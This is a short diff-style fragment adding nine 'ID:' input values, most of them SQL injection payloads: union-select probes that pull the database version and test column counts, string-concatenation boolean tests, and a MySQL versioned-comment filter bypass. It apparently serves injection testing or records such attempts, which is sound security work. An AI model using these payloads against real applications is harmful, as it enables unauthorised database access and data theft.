@@ -1,0 +1,9 @@
+ID:-1') union select 1,version(),3-- 
+ID:-1') union select 1,2,3-- 
+ID:1
+ID:1
+ID:a')||('1
+ID:a')||('a
+ID:a')||('1
+ID:a')||('a
+ID:a') /*!50000UNION*/ /*!50000SELECT*/ 1,2,3 -- '
